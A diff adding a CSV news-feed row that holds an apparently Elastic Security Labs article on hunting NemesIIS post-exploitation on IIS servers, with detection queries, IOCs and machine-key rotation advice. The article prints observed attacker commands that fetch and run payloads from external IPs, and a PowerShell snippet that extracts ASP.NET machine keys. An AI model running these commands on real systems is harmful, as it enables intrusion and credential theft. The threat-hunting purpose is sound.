@@ -1,4 +1,497 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text
+6b09cb6af7b4,747ae08aa600,2026-12-10 20:00 UTC,Vulnerabilities & Patching,Elastic Security,Elastic Security Labs,Vulnerability Management; File Security; Endpoint Security,Article,Beyond the exploit: Hunting NemesIIS post-exploitation in the wild,https://www.elastic.co/security-labs/threat-command/nemesiis-post-exploitation-hunting-iis,"Osquery found all eight known matches at their original paths with unchanged SHA-256 hashes, both before and after the first post-reboot ASP","We reviewed roughly 19,000 alerts from 630 IIS servers in the 24 hours after NemesIIS (CVE-2026-142748) exploitation went widespread. About 280 showed exploitation or post-exploitation activity, mostly automated execution checks, along with machine-key searches, ASPX web shell writes, cloud credential requests, and payload delivery.
+
+Patching does not change a machine key an attacker has already read. In our lab, we forged an authentication cookie from a stolen ASP.NET machine key, and on a server no longer exposed to the exploit it still opened a protected page. It kept working until we rotated the key.
+
+Even with no IIS access logs, evidence can remain on disk. Runtime compilation can leave .compiled records in Temporary ASP.NET Files, and our osquery and YARA hunt matched 8 of 8 exploit artifacts against 0 of 8 benign controls.
+
+This post covers the activity under w3wp.exe, the hunts, the IOCs, and machine-key recovery. For the request-layer ES|QL rules that catch the NemesIIS URL and the iis2bleed (CVE-2026-145705) 404/206 correlation, see When the web shell never lands: Detecting NemesIIS and iis2bleed (9 December 2026).
+
+NemesIIS activity observed in the wild
+
+Between December 9 at 09:40 UTC and December 10 at 09:55 UTC, we reviewed approximately 19,000 alerts across 630 agents where w3wp.exe was the parent process. Around 280 agents exhibited commands consistent with exploitation or post-exploitation, including execution markers, discovery, credential searches, and payload downloads. The remaining alerts included ordinary IIS activity. The figure below summarizes some of the most commonly observed telemetry.
+
+The activity ramped up from a quiet baseline on December 9, which the next chart shows hour by hour.
+
+Most confirmed hosts stopped at a check. A minority searched for secrets or fetched a payload. The payloads do not share one infrastructure. After bucketing these attacks, we observed the following overview:
+
+Bucket
+
+Agents
+
+What the commands do
+
+Machine-key search
+
+~60
+
+findstr for machineKey in IIS and .NET configuration files
+
+Runtime machine-key reflection
+
+~15
+
+PowerShell reads ValidationKeyInternal and DecryptionKeyInternal from memory
+
+ASPX webshell delivery
+
+~30
+
+Base64 blob decoded or written into a webroot as an .aspx page
+
+Secret and configuration search
+
+~20
+
+Recursive file search for configs, keys, certificates, backups, and cloud credential files
+
+Cloud metadata requests
+
+~20
+
+AWS, Azure, and Google Cloud token endpoints queried with curl.exe
+
+Payload loaders
+
+~15
+
+Batch loader family A, MinerMonitor install-1.bat, FinalNimAgent delivery
+
+Scheduled-task persistence
+
+~10
+
+schtasks /create pointing at a dropped payload
+
+WMI execution
+
+~5
+
+wmic process call create launching a downloaded binary
+
+Shellcode injection
+
+~5
+
+Shellcode indicators, one with direct Endpoint memory-protection evidence
+
+NemesIIS execution markers and host discovery
+
+About 2,400 alerts on about 100 agents contained the string NEMESIIS. About 4,300 alerts on about 100 agents wrote command output to C:\Windows\TEMP\o_ plus six characters and .txt.
+
+Discovery commands were whoami (about 1,200 alerts), hostname, ipconfig, and systeminfo. A one-line arithmetic check (set /a) was used the same way.
+
+The operator wrappers reuse a small set of markers. They make useful hunting strings, because they sit in the command line of the child that the IIS worker launched.
+
+Why vbc.exe appears under IIS worker processes
+
+w3wp.exe started vbc.exe from C:\Windows\Microsoft.NET\Framework64\v4.0.30319\ (about 300 alerts, about 50 agents), aimed at Temporary ASP.NET Files (Figure 3). That is the VB compiler ASP.NET uses when a page is built. Normal applications compile pages too. Treat vbc.exe as supporting evidence next to a child shell or a NemesIIS URL hit, not as a verdict by itself.
+
+ASP.NET machine key and secret harvesting
+
+About 240 alerts on about 20 agents searched configuration for keys. Operators went after them two ways.
+
+Searching files finds explicit keys. The findstr for machineKey ran under C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\*.config and under the site web.config. One variant tests for the site file first, prints __NO_WEBCONFIG__ if it is missing, and writes its output to C:\Windows\TEMP\o_<random>.txt.
+
+A smaller set listed C:\ProgramData\Microsoft\Crypto\RSA\MachineKeys and searched process environment variables for cloud and payment API key prefixes.
+
+Secret and configuration search. The first command lists files matching a long list of sensitive extensions. The second searches the webroot for keywords. The third searches the IIS and .NET configuration for machineKey. Operators often ran all three on the same host. The retained example was prevented.
+
+Runtime extraction. The reflection body reads the non-public key properties, prints both byte arrays as hexadecimal, adds the algorithms and compatibility mode, and appends a NemesIISEND-<suffix> marker:
+
+Add-Type -AssemblyName System.Web $k = [System.Web.Configuration.WebConfigurationManager]::GetSection('system.web/machineKey') $f = [System.Reflection.BindingFlags]'NonPublic,Instance' $v = $k.GetType().GetProperty('ValidationKeyInternal', $f).GetValue($k, $null) $d = $k.GetType().GetProperty('DecryptionKeyInternal', $f).GetValue($k, $null) 'validationKey=' + (($v | % { $_.ToString('X2') }) -join '') 'decryptionKey=' + (($d | % { $_.ToString('X2') }) -join '') 'validation=' + $k.Validation; 'decryption=' + $k.Decryption; 'compatMode=' + $k.CompatibilityMode
+
+The retained attempt was blocked and no key output was retained.
+
+Does patching NemesIIS invalidate a stolen machine key?
+
+The December .NET update does not change a key that was already read. A stolen validation key can still forge authentication cookies, and on a Web Forms app it can still sign ViewState, after CVE-2026-142748 is patched. In our isolated lab, IIS2Bleed exposed the complete explicit machine key. A cookie generated off-host changed a protected request from 302 to 200, remained accepted after the vulnerable HTTP/2 entry path was disabled, and failed only after key rotation. The accepted replay appeared as an ordinary IIS 200 and generated no endpoint process tree.
+
+Cloud metadata and credential requests from IIS workers
+
+About 375 alerts on about 17 agents called cloud metadata from a child of w3wp.exe. Three shapes:
+
+Cloud metadata requests from an IIS worker child process are consistent with attempts to obtain cloud credentials. Review cloud audit logs, revoke or invalidate exposed sessions where supported, and restrict or replace affected identity permissions. A request alone does not prove credentials were returned.
+
+NemesIIS payload download and execution chains
+
+About 400 alerts on about 35 agents. Several chains, not one family. Representative commands:
+
+certutil -urlcache -f ""http://182[.]255[.]88[.]100/install-1.bat"" ""%TEMP%\i.bat"" powershell -c $b='C:\ProgramData\b.bat'; (New-Object Net.WebClient).DownloadFile('http://180[.]71[.]194[.]241:5999/s',$b); &$b; Remove-Item -Force $b curl.exe http://132[.]243[.]175[.]158:8008/FinalNimAgent.exe -o iis2.exe && start iis2.exe curl.exe -fsS -o C:\Windows\Temp\main.exe https://near-copper-alligator[.]myfilebase[.]com/ipfs/QmPkifwT7mQMdgm7Cs8ppLyMAb15XMcvVU5qfhfT8B2YUW certutil -urlcache -split -f https://localaiphotoshop[.]com/files/rns.exe C:\Users\Public\Music\rns.exe mshta.exe http://2[.]57[.]122[.]129:9099/inst787795.hta
+
+Other observed stages are summarized below. The table records what the command line shows. Alert telemetry from this window did not include SHA256 values for those downloaded files, and a download command does not prove the file arrived.
+
+Delivery
+
+Artifact
+
+Observed
+
+install.ps1 from 45.39.198[.]18
+
+Loader invoked with c05, that address, and port 443
+
+Matches the loader already described in public reporting
+
+m25.exe
+
+Saved as C:\Windows\Temp\zz.exe
+
+Started
+
+cfa64.exe and run.exe from 186.240.199[.]73
+
+Executables
+
+Port 8080 and HTTPS delivery
+
+sspicli.dll
+
+C:\Users\Public\Music
+
+DLL placed
+
+mswsock.dll and ms-render.exe from localaiphotoshop[.]com
+
+C:\Users\Public
+
+Files placed
+
+runtime.png
+
+Saved as runtime.dll, loaded with rundll32
+
+DLL load command
+
+In-memory PowerShell cradle
+
+iex / irm against 149.104.111[.]71 and 149.104.111[.]81
+
+Nothing written to disk by the command
+
+PowerShell scripts
+
+filebin[.]net/nemesiis2026/, staged to C:\Windows\Temp\p.ps1
+
+Script staged
+
+.aspx file
+
+Written under C:\inetpub\wwwroot (including shell.aspx), from un[.]info[.]np
+
+Possible webshell
+
+Anonymous FTP
+
+172.105.169[.]125
+
+Transfer command
+
+One host also looked up Ethereum RPC names. nltest /domain_trusts appeared on one host. That is the clearest step past local discovery in this set.
+
+The clearest example of competing delivery is one host where unrelated payload commands arrived over about eight hours, each with different infrastructure and a different goal. A second host ran a blocked mshta.exe launch about six hours after a metadata sweep.
+
+Two wrappers are worth recognizing. The MinerMonitor delivery tries certutil first, falls back to PowerShell if the file is missing, and echoes its own status. The encoded PowerShell commands launch hidden through cmd.exe, and the decoded commands we reviewed posted host inventory to a remote service.
+
+ASPX webshell delivery into the IIS webroot
+
+The most durable artifact in the cohort is a command webshell. One host shows the full lead-up: a marker-wrapped directory listing, then, about 75 minutes later, two near-identical commands that decode a Base64 blob into two randomly named .aspx files in the webroot.
+
+Webshell writes and in-process shellcode inside w3wp.exe
+
+Child-process telemetry sees nothing when the payload stays inside the worker. One host shows both sides. PowerShell wrote an ASPX page and probed writable directories, then a thread started from unbacked memory inside w3wp.exe.
+
+WMI execution, crypto mining, and persistence
+
+The clearest compromise sequence in the data ran through WMI. It carries the strongest outcome evidence of the selected cases: an unsigned binary started under WmiPrvSE.exe and resolved a mining-pool domain.
+
+About 34 minutes later the same host repeated the probe and the WMI download for a second payload, agent.exe.
+
+agent.exe created a SYSTEM-level scheduled task for itself and then started a credentialed network-execution utility with an NTLM hash and the atexec method against an internal address. The same window also shows a Defender exclusion for C:\Windows\System32\comsvcs.dll, which fits credential-dumping preparation but is not itself a dump. No remote logon or command result was retained.
+
+Elastic detections that fired on NemesIIS activity
+
+These are the Elastic rules that carried the confirmed behavior, grouped by the bucket they fired on. The IIS lineage rules fire across every bucket and appear first. Rules that fired on this activity but belong to none of the named buckets are listed under Misc.
+
+Bucket
+
+Public protections that fired
+
+All buckets (IIS worker lineage)
+
+Suspicious Microsoft IIS Worker Descendant, Suspicious Microsoft IIS Child Process, Web Shell Detection: Script Process Child of Common Web Processes
+
+Execution checks and host discovery
+
+Whoami Process Activity, System Information Discovery via Windows Command Shell, Windows Account or Group Discovery
+
+Secret and machine-key search
+
+Suspicious Windows Command Shell Execution, Suspicious Microsoft IIS Worker Descendant
+
+Runtime machine-key reflection
+
+Suspicious Microsoft IIS Worker Descendant, Suspicious PowerShell Script with .NET Reflection (one agent)
+
+Cloud metadata requests
+
+Suspicious Microsoft IIS Worker Descendant
+
+Payload loaders and miner delivery
+
+Suspicious PowerShell Execution, Suspicious PowerShell Downloads, Ingress Transfer via Windows Utility, Ingress Tool Transfer via CURL, Bitsadmin Activity, Script Execution via Microsoft HTML Application, Execution from Unusual Directory - Command Line, Malware Prevention Alert
+
+ASPX webshell delivery
+
+Payload Decoded via CertUtil (10 agents), Suspicious Windows Command Shell Execution
+
+In-process shellcode
+
+Endpoint memory threat prevention (shellcode_thread), Potential Shellcode Injection via a WebShell, Potential Shellcode Injection via CLR, Shellcode Behavior from Unusual Memory
+
+WMI execution, mining, and persistence
+
+Windows Defender Exclusions via WMI, Process Creation from an Unusual WMI Client, Suspicious Execution via Windows Management Instrumentation, Suspicious Scheduled Task Creation, Potential Crypto Mining Activity
+
+Misc.
+
+Suspicious Windows Server Update Service Child Process, File or Directory Deletion Command, Unusual Process Extension
+
+The request-layer rules from the 9 December post remain the way to see the exploit attempt itself: Potential NemesIIS ASP.NET Remote Code Execution Attempt, and Potential IIS HTTP.sys Memory Disclosure via iis2bleed. Pair them with the endpoint rules above. A URL hit with no child process can still have run code in-process. A child process with no URL hit can still be this campaign if IIS logging was off.
+
+How to hunt for NemesIIS evidence of compromise
+
+Start with exposed IIS hosts, including those without request logs. The following hunts complement the request-layer rules and observed indicators. A negative result does not establish that a server was never compromised.
+
+Your situation
+
+Run this
+
+IIS access logs available
+
+Request-layer ES|QL rules from the 9 December post, plus the machine-key access-log hunt
+
+No IIS access logs
+
+osquery and YARA compilation-cache hunt
+
+Server already rebooted
+
+Compilation-cache hunt still applies if the cache was not cleared
+
+Endpoint telemetry available
+
+File creation and web-shell ES|QL hunts, plus the IIS worker KQL hunt
+
+A suspect DLL path in hand
+
+Library load ES|QL query against logs-endpoint.events.library-*
+
+Checking webroots for dropped web shells
+
+osquery .aspx and .ashx webroot inventory
+
+After machine key rotation
+
+Windows event 1316 ViewState validation failure hunt
+
+NemesIIS artifacts in the ASP.NET compilation cache
+
+Runtime compilation can leave .compiled records in Temporary ASP.NET Files. The osquery hunt below uses YARA to identify a VB.NET directive breakout inside the virtualPath attribute and annotates supporting API references. It returns the cache path, creation time where available, and SHA-256 for investigation.
+
+In our lab, the hunt matched 8 of 8 exploit artifacts and 0 of 8 benign controls. This is a small controlled test, not a production false-positive estimate. Results depend on the artifacts remaining in the cache. Include any custom compilation tempDirectory in cache_roots; run with sufficient file access and preserve matching records before clearing the cache.
+
+WITH windows_root(root) AS ( SELECT data FROM registry WHERE key = 'HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion' AND name = 'SystemRoot' ), cache_roots(root) AS ( SELECT root || '\Microsoft.NET\Framework\v4.0.30319\Temporary ASP.NET Files' FROM windows_root UNION ALL SELECT root || '\Microsoft.NET\Framework64\v4.0.30319\Temporary ASP.NET Files' FROM windows_root -- Add UNION ALL SELECT 'D:\SiteCache' here for a site's configured compilation tempDirectory. ) SELECT DISTINCT 'Possible NemesIIS code injection in a cached ASP.NET page' AS finding, 'VB directive closure and line break in virtualPath' || CASE WHEN instr(y.matches, 'vp_response') > 0 THEN ' | HTTP response API' ELSE '' END || CASE WHEN instr(y.matches, 'vp_machine_name') > 0 THEN ' | Environment.MachineName' ELSE '' END || CASE WHEN instr(y.matches, 'vp_dns_hostname') > 0 THEN ' | Dns.GetHostName' ELSE '' END || CASE WHEN instr(y.matches, 'vp_process_start') > 0 THEN ' | Process.Start' ELSE '' END AS matched_evidence, f.filename AS cache_record, strftime('%Y-%m-%dT%H:%M:%SZ', nullif(f.btime, 0), 'unixepoch') AS cache_created_utc, y.path AS path, (SELECT h.sha256 FROM hash AS h WHERE h.path = f.path) AS cache_record_sha256, ( SELECT CASE WHEN count(link.count) = count(*) AND count(DISTINCT d.path) FILTER (WHERE link.count > 0) = 1 THEN min(d.path) FILTER (WHERE link.count > 0) END FROM file AS d LEFT JOIN yara_file AS link ON link.path = f.path AND link.sigrule = 'rule linked_dll { strings: $ref = /(\xEF\xBB\xBF)?(<\?xml[^<>]*\?>[ \t\r\n]*)?<preserve([ \t\r\n]+[A-Za-z_:][A-Za-z0-9_.:-]*=""[^""<]*"")*[ \t\r\n]+assembly=""' || replace(substr(d.filename, 1, length(d.filename) - 4), '.', '[.]') || '([.][dD][lL][lL])?""/ condition: $ref at 0 }' WHERE d.directory = f.directory AND d.type = 'regular' AND lower(d.filename) GLOB 'app_web_*.dll' AND d.filename NOT GLOB '*[^A-Za-z0-9_.-]*' ) AS dll_path FROM cache_roots AS r CROSS JOIN file AS f CROSS JOIN yara_file AS y WHERE f.path LIKE r.root || '\%%' AND f.filename LIKE '%.compiled' AND f.type = 'regular' AND y.path = f.path AND y.sigrule = 'rule aspnet_vb_virtualpath_directive { strings: $escape = / virtualPath=""[^""]{0,4096}(&quot;|\xE2\x80[\x9C\x9D]|\xEF\xBC\x82)[ \t]*(,|\xEF\xBC\x8C)[ \t]*[-+]?[0-9]+([sSiIlLdDfFrR%@!#]|&amp;)?[ \t]*(\)|\xEF\xBC\x89)[ \t]*(\xE2\x80[\xA8\xA9]|\xC2\x85|&#x[AD];){1,2}[ \t]*[A-Za-z_#:\x5B]/ condition: $escape } rule vp_response { strings: $api = / virtualPath=""[^""]{0,4096}\b(HttpContext[ \t]*\.[ \t]*Current[ \t]*\.[ \t]*Response\b|Response[ \t]*\.[ \t]*(Write|Headers|AddHeader|End)\b)/ nocase condition: aspnet_vb_virtualpath_directive and $api } rule vp_machine_name { strings: $api = / virtualPath=""[^""]{0,4096}\bEnvironment[ \t]*\.[ \t]*MachineName\b/ nocase condition: aspnet_vb_virtualpath_directive and $api } rule vp_dns_hostname { strings: $api = / virtualPath=""[^""]{0,4096}\bDns[ \t]*\.[ \t]*GetHostName\b/ nocase condition: aspnet_vb_virtualpath_directive and $api } rule vp_process_start { strings: $api = / virtualPath=""[^""]{0,4096}\bProcess[ \t]*\.[ \t]*Start\b/ nocase condition: aspnet_vb_virtualpath_directive and $api }' AND y.count > 0;
+
+Run the hunt early and preserve matching .compiled files before remediation when possible. If the server has already rebooted, run it anyway. On one Windows Server 2025 host, we rebooted without applying an update. Osquery found all eight known matches at their original paths with unchanged SHA-256 hashes, both before and after the first post-reboot ASP.NET request. An empty result after cache cleanup is inconclusive.
+
+Did IIS load the generated assembly?
+
+In one lab run, the hunt found default.aspx.1d048950.compiled. Its assembly field pointed to App_Web_default.aspx.1d048950.bdd2djhb.dll in the same cache directory. During the same request, Elastic Defend recorded w3wp.exe loading that exact DLL. The client received the server's hostname in the response, confirming that the marker code ran.
+
+To check a hit on your server, copy the DLL path and Elastic Agent ID (agent.id) from the Osquery result. In Discover, set the time range to the suspected request window. Paste both values into the query below.
+
+FROM logs-endpoint.events.library-* | WHERE agent.id == ""AGENT_ID"" AND event.action == ""load"" AND TO_LOWER(process.name) == ""w3wp.exe"" AND TO_LOWER(dll.path) == TO_LOWER(""""""FULL_DLL_PATH"""""") | KEEP @timestamp, host.name, agent.id, process.name, process.pid, process.entity_id, dll.path
+
+Each hit identifies the IIS worker that loaded the DLL. Use process.entity_id to follow that worker's activity. If the search returns no rows, check whether library events were collected for that endpoint and time window.
+
+Hunting for unexpected App_Web assemblies in the ASP.NET cache
+
+The Osquery/YARA hunt looks for the VB.NET directive breakout in .compiled metadata. When you don't already have a suspect DLL, file creation events give you a broader starting point. In our lab, legitimate and exploit-generated assemblies shared the same imphash. Generated DLL hashes are useful for incident-specific pivots, not as a stable exploit signature.
+
+A complementary investigation is to inventory generated App_Web assemblies and compare page-associated names and corresponding compiled virtualPath records against the known-good deployment for the same application. Prioritize unexpected page associations, especially when accompanied by suspicious VB compilation or IIS worker activity.
+
+The query below looks for DLL creation events under Temporary ASP.NET Files. If the application sets a custom tempDirectory, include that path with OR in the directory filter.
+
+FROM logs-endpoint.events.file-* | WHERE event.action == ""creation"" AND file.extension == ""dll"" AND file.path IS NOT NULL | EVAL p = TO_LOWER(file.path) | WHERE p LIKE ""*temporary asp.net files*"" AND p LIKE ""*app_web_*.dll"" | KEEP @timestamp, host.name, process.name, file.name, file.path | SORT @timestamp DESC
+
+This query inventories candidate assemblies; it does not establish that a page is absent. Validate the corresponding virtualPath against the site's actual deployment inventory, including custom compilation directories, precompiled applications and legitimate generated or batched assembly names. A mismatch is a strong investigative lead, not standalone proof of exploitation.
+
+Hunting for dropped web shells with osquery
+
+A web shell can appear as a new handler in an upload directory or as code added to a page the application already serves. To look for either, compare the files on the server with the trusted release deployed to that site. The query below inventories .aspx pages and .ashx handlers under common IIS roots, regardless of modification time.
+
+WITH site(root, scope_id) AS ( VALUES ('C:\inetpub\wwwroot', 'IIS'), ('C:\Windows\Web\RDWeb\Pages', 'RD Web Access'), ('C:\Program Files\Windows Server\Bin\WebApps\Site', 'Windows Server Essentials') -- To include another site or upload root, uncomment and edit the next line (omit the trailing backslash). -- , ('D:\Sites\Portal', 'Portal') ) SELECT s.scope_id, substr(f.path, length(s.root) + 2) AS relative_path, (SELECT h.sha256 FROM hash AS h WHERE h.path = f.path) AS sha256, f.size, f.mtime FROM site AS s CROSS JOIN file AS f WHERE f.path LIKE s.root || '\%%' AND lower(substr(f.path, 1, length(s.root) + 1)) = lower(s.root || '\') AND f.type = 'regular' AND (lower(f.filename) LIKE '%.aspx' OR lower(f.filename) LIKE '%.ashx');
+
+Start with paths absent from the release and files whose SHA-256 differs at the same relative path. Check deployment history and look for requests to the URL IIS maps to the file. Even when the page matches, compare its .cs or .vb code-behind file or its precompiled application DLL with the release.
+
+Hunting for web-shell creation and IIS application tampering with Elastic Defend
+
+This ES|QL hunt identifies server-side script changes in common web roots and script, configuration or DLL writes by IIS workers. Expand the paths to actual site roots and baseline legitimate deployments. Results are sorted by the most recent file activity.
+
+FROM logs-endpoint.events.file-* | WHERE event.action IN (""creation"", ""modification"", ""rename"") AND file.path IS NOT NULL | EVAL p = TO_LOWER(file.path) | WHERE p RLIKE """""".*(inetpub|wwwroot|www|htdocs).*[.](aspx|ashx|asmx|ascx|cshtml|asp|cer)"""""" OR ( process.name == ""w3wp.exe"" AND p RLIKE """""".*[.](aspx|ashx|asmx|ascx|config|dll|asp|cer)"""""" ) | KEEP @timestamp, host.name, user.name, process.name, event.action, file.path | SORT @timestamp DESC
+
+Correlate these results with unexpected IIS worker descendants, outbound connections, credential searches, and the indicators below. Preserve suspicious files and metadata without executing them.
+
+How to investigate potential ASP.NET machine key compromise
+
+Classic ASP.NET uses machine-key material to protect authentication cookies and ViewState. If an attacker obtains the applicable keys, they may forge authentication state or, in vulnerable Web Forms configurations, craft accepted ViewState that leads to code execution.
+
+The December updates do not invalidate stolen keys. This makes credential recovery a separate incident-response task even after the server is patched.
+
+Risk
+
+Fixed by the December 2026 updates
+
+Requires machine key rotation
+
+New NemesIIS code execution (CVE-2026-142748)
+
+Yes, .NET Framework update
+
+n/a
+
+iis2bleed memory disclosure (CVE-2026-145705)
+
+Yes, separate Windows update
+
+n/a
+
+Forged authentication cookies from a stolen key
+
+No
+
+Yes
+
+ViewState forgery on Web Forms applications
+
+No
+
+Yes
+
+Existing web shells and persistence
+
+No
+
+No, requires removal or rebuild from a trusted image
+
+Identify potentially impacted hosts
+
+A confirmed NemesIIS RCE should be treated as a potential compromise of every explicit machine key and secret readable by the affected application pool. In-process key theft is read-only and may produce no distinct Endpoint event.
+
+Hunting machine key targeting in IIS access logs
+
+Search logged request targets for references to key fields, configuration APIs and automatic key storage. Keywords alone do not establish an injected source or a successful read; correlate with the NemesIIS request-layer detection.
+
+FROM logs-iis.access-* | WHERE event.dataset == ""iis.access"" AND url.original IS NOT NULL | EVAL u = TO_LOWER(URL_ENCODE_COMPONENT(URL_DECODE(URL_DECODE(url.original)))) // Key/config target combined with a likely read/configuration operation. | WHERE u RLIKE """""".*(machinekey|machinekeysection|validationkey|decryptionkey|autogenkeyv4|s_autogenkeys|web[.]config).*"""""" AND u RLIKE """""".*(readalltext|readallbytes|openwebconfiguration|getsection|webconfigurationmanager|configurationmanager|registry|headers).*"""""" | KEEP @timestamp, host.name, source.ip, http.request.method, http.response.status_code, http.request.body.bytes, url.original | SORT @timestamp DESC
+
+Hunting machine key discovery in process telemetry
+
+Search historical process telemetry for IIS worker descendants accessing machine-key configuration or automatic key storage. The following KQL hunt identifies direct IIS worker children. Pivot through the process tree to find grandchildren, such as findstr.exe or reg.exe launched through cmd.exe. A match is a starting point for investigation, not proof of exfiltration.
+
+process.parent.name:""w3wp.exe"" and process.command_line:(*machineKey* or *validationKey* or *decryptionKey* or *AutoGenKeys* or *MachineKeys*)
+
+Review PowerShell script blocks (4104), Sysmon process creation (1), or Windows process creation (4688 with command-line auditing). For future file-read visibility, configure targeted SACLs and collect Security event 4663, baselining normal IIS reads. Preserve command output files matching C:\Windows\Temp\o_??????.txt and inspect them securely for key values. Do not collect raw keys into alert fields or tickets.
+
+A suspicious key search warrants treating the material as potentially exposed. Finding a key value in an output file establishes collection to disk, not necessarily external exfiltration. If no evidence remains, assess exposure and logging gaps before ruling out compromise.
+
+NemesIIS remediation and ASP.NET machine key rotation
+
+Isolate affected hosts and preserve IIS logs, endpoint evidence, suspicious files and compilation-cache records. Apply the December 2026 .NET Framework update for CVE-2026-142748 and Windows update for CVE-2026-145705, then restart as required. Investigate web shells, downloaded payloads and persistence; rebuild from a trusted image when arbitrary execution or persistence is confirmed.
+
+Inventory effective machine-key configuration for each classic ASP.NET application, including site web.config, inherited framework web.config and machine.config, and automatic keys associated with application-pool identities. Check 32-bit and 64-bit framework configuration and legacy branches where installed.
+
+Generate replacement material locally using a cryptographically secure random generator or IIS Manager. For applications compatible with Framework45, HMACSHA256 and AES are appropriate choices; verify compatibility before changing algorithms. Store secrets securely and do not use online key generators.
+
+Replace compromised explicit keys and address exposed automatic key material using a supported, tested procedure for the affected framework and identity. Coordinate the same new key across nodes of the same application in a web farm. Do not share one key across unrelated applications or indiscriminately delete registry subkeys.
+
+Recycle affected pools, verify effective configuration and application functionality, and invalidate old authentication sessions as appropriate. Rotate connection strings, service-account credentials and potentially exposed cloud credentials separately.
+
+What to monitor after NemesIIS remediation
+
+Continue monitoring suspicious IIS worker descendants, file changes and IOC matches.
+
+Patched servers can still receive exploit-shaped requests; verify patch status and investigate accompanying execution evidence.
+
+Monitor ViewState validation failures after rotation
+
+In lab testing, ViewState protected with the old key resulted in HTTP 500 and ASP.NET Application event 1316 (provider ASP.NET 4.0.30319.0, health event code 4009, detail 50204: Viewstate was invalid). With the Windows Application channel collected by the System integration, hunt for related failures:
+
+FROM logs-system.application-* | WHERE event.code == ""1316"" AND winlog.provider_name RLIKE """"""ASP[.]NET.*"""""" AND message RLIKE """""".*(Event code: 4009|Viewstate verification failed|Viewstate was invalid).*"""""" | KEEP @timestamp, host.name, event.code, log.level, winlog.provider_name, message | SORT @timestamp DESC
+
+Stale Forms Authentication cookies may instead result in a login redirect or HTTP 401, without a ViewState event. Expect some failures immediately after planned rotation. Investigate sustained or repeated failures beyond the expected session lifetime, especially alongside suspicious IIS worker execution. These events alone do not establish malicious key reuse.
+
+Key takeaways
+
+Pair request-layer rules with endpoint monitoring under w3wp.exe. When IIS access logs are missing, hunt the ASP.NET compilation cache for residual .compiled records and preserve matches before clearing the cache.
+
+Patch both CVE-2026-142748 and CVE-2026-145705, then rotate potentially exposed ASP.NET machine keys and other secrets. The December updates do not invalidate a machine key an attacker has already read, so a stolen key can still forge authentication cookies or sign ViewState until rotation.
+
+Investigate beyond the initial probe. Observed post-exploitation included ASPX web shells, cloud credential requests, payload loaders, and scheduled-task persistence; rebuild from a trusted image when arbitrary execution or persistence is confirmed.
+
+Continue monitoring after remediation for follow-on w3wp.exe activity, web-root changes, and sustained ViewState validation failures (Event 1316) rather than treating a successful update as the end of incident response.
+
+Indicators of compromise (IOCs)
+
+The following defanged indicators were observed in suspicious IIS post-exploitation activity during our analysis window. Some infrastructure may be shared or legitimately operated. Use these indicators alongside behavioral telemetry and investigation context rather than as standalone evidence of compromise. No customer hostnames, accounts or internal addresses are included.
+
+Indicator type
+
+Indicator
+
+Observed activity
+
+Domain
+
+localaiphotoshop[.]com
+
+rns.exe, mswsock.dll, ms-render.exe
+
+Domain
+
+near-copper-alligator.myfilebase[.]com
+
+IPFS fetch of main.exe / main.lua. CIDs QmPkifwT7mQMdgm7Cs8ppLyMAb15XMcvVU5qfhfT8B2YUW and QmYVycEat4HtVYPtqF2mam8uPQEi6qadPWELWzzpCgpiw6
+
+Domain
+
+xmr-eu1.nanopool[.]org
+
+DNS lookup by winhost.exe (mining pool)
+
+URL path
+
+filebin[.]net/nemesiis2026/*.ps1
+
+PowerShell staged to C:\Windows\Temp\p.ps1
+
+URL
+
+un[.]info.np path under /users/app_protected_files/ ending in .aspx
+
+Written under the site root as shell.aspx
+
+URL
+
+docushare.b-cdn[.]net/GetDocumentByName.php?path=abc.zip
+
+Zip dropped in C:\Users\Public
+
+IP:port
+
+180.71.194[.]241:5999 and :9999 path /s
+
+Saved as C:\ProgramData\b.bat, execu [truncated for CSV - full text is in the JSON export]"
 a4262cdb8cef,a4262cdb8cef,2026-12-10 10:48 UTC,"Attacks, Breaches & Threat Intel",Elastic Security,Elastic Security Labs,Endpoint Security,Article,PHANTOMPULSE revisited: a new resolver and persistent PowerShell,https://www.elastic.co/security-labs/threat-command/phantompulse-blockchain-c2-powershell,"These portals may provide an operator interface for the malware, although their exact role remains unconfirmed","PHANTOMPULSE's operators read our research and patched the weakness that it exposed. Our earlier research posts covered delivery through abused Obsidian plugins and a blockchain command-and-control (C2) mechanism. The second research post showed a resolver that anyone could redirect with a single transaction. The updated resolver still reads its C2 URL from Ethereum, Base, and Optimism, but the fixed 0x580c prefix that hunting relied on is gone, and the key now comes from a 32-byte secret that the wallet address alone won’t reproduce. PowerShell runs inside the implant's own process, so powershell.exe never appears in the process tree. We also recovered the loader that decrypts and maps the payload.
 
 Key takeaways
